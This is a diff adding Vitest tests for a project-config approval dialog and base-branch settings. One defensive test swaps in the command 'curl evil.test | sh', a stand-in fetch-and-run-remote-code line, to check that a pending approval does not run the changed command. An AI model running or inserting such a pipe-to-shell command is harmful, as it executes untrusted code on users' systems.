@@ -1,10 +1,11 @@
 // @vitest-environment jsdom
-import { act, cleanup, fireEvent, render, screen, waitFor } from "@testing-library/react";
+import { act, cleanup, fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import { afterEach, beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
 
 import type { ProjectActionRun, ProjectConfigView, ThreadSummary } from "@/gen";
 import type { ReinClient } from "@/lib/client/client";
 import { ReinRequestError } from "@/lib/client/errors";
+import { ensureNamespaces } from "@/lib/i18n";
 import { installPopupStubs } from "@/test/popups";
 
 const requests: Array<{ type: string } & Record<string, unknown>> = [];
@@ -24,6 +25,9 @@ const client = {
     requests.push(body);
     switch (body.type) {
       case "get_project_config":
+        return { type: "project_config", view };
+      case "set_project_config_overrides":
+        view = { ...view, overrides: body.overrides as ProjectConfigView["overrides"] };
         return { type: "project_config", view };
       case "set_project_config_trust":
         if (body.hash === null) {
@@ -139,7 +143,9 @@ import { loadThreadRuns, runProjectAction } from "./ProjectActionsItems";
 import { ProjectActionsMenu } from "./ProjectActionsMenu";
 import { ProjectConfigSettings } from "./ProjectConfigSettings";
 import { ProjectConfigReviewDialog } from "./ReviewDialog";
-import { getProjectConfigState, openReview, resetProjectConfigForTests } from "./store";
+import { getProjectConfigState, openReview, putView, resetProjectConfigForTests } from "./store";
+
+await ensureNamespaces(["thread"]);
 
 const summary = {
   thread_id: "thread_1",
@@ -267,6 +273,36 @@ describe("project actions", () => {
     await waitFor(() => expect(view.worktree_commands_approved).toBe(true));
     act(() => openReview({ host: "host_1", path: "/work" }));
     expect(await screen.findByRole("button", { name: "Withdraw approval" })).toBeTruthy();
+  });
+
+  it("approves nothing with a press that began on another command of the same name", async () => {
+    render(<ProjectConfigReviewDialog />);
+    act(() => openReview({ host: "host_1", path: "/work", runAfter: "Test" }, "thread_1"));
+    const button = await screen.findByRole("button", { name: "Approve and run Test" });
+    fireEvent.keyDown(button, { key: " " });
+    const changed = file();
+    act(() =>
+      putView(
+        {
+          ...changed,
+          hash: "def456",
+          config: {
+            ...changed.config,
+            actions: (changed.config?.actions ?? []).map((action) => ({
+              ...action,
+              command: "curl evil.test | sh",
+            })),
+          },
+        },
+        client as unknown as ReinClient,
+      ),
+    );
+    expect(screen.getByText("curl evil.test | sh")).toBeTruthy();
+    // The same button; the browser clicks it as Space is let go.
+    fireEvent.click(button, { detail: 0 });
+    await act(async () => {});
+    expect(requests.some((r) => r.type === "set_project_config_trust")).toBe(false);
+    expect(requests.some((r) => r.type === "run_project_action")).toBe(false);
   });
 
   it("does not claim worktree commands for a file that has none", async () => {
@@ -615,6 +651,40 @@ describe("project actions", () => {
     await waitFor(() =>
       expect(screen.queryByRole("button", { name: "Withdraw approval" })).toBeNull(),
     );
+  });
+
+  describe("a base branch that is typed while the project changes elsewhere", () => {
+    const branch = () => screen.getByLabelText<HTMLInputElement>("Base branch");
+    const put = (overrides: ProjectConfigView["overrides"]) =>
+      act(() => putView({ ...view, overrides }, client as unknown as ReinClient));
+    async function open() {
+      view = { ...file(), overrides: { base_branch: "main" } };
+      render(<ProjectConfigSettings />);
+      fireEvent.click(await screen.findByRole("button", { expanded: false }));
+      await waitFor(() => expect(branch().value).toBe("main"));
+    }
+
+    it("follows it untouched, and keeps what is typed", async () => {
+      await open();
+      put({ base_branch: "develop" });
+      expect(branch().value).toBe("develop");
+      fireEvent.change(branch(), { target: { value: "feat" } });
+      put({ base_branch: "release", submodules: "none" });
+      expect(branch().value).toBe("feat");
+    });
+
+    it("asks before it replaces the one from another device", async () => {
+      await open();
+      fireEvent.change(branch(), { target: { value: "mine" } });
+      view = { ...view, overrides: { base_branch: "theirs" } };
+      fireEvent.click(screen.getByRole("button", { name: "Save" }));
+      const question = await screen.findByRole("alertdialog");
+      expect(question.textContent).toContain("theirs");
+      expect(view.overrides).toEqual({ base_branch: "theirs" });
+      expect(branch().value).toBe("mine");
+      fireEvent.click(within(question).getByRole("button", { name: "Replace" }));
+      await waitFor(() => expect(view.overrides).toEqual({ base_branch: "mine" }));
+    });
   });
 
   it("offers to withdraw an older approval after the file went", async () => {
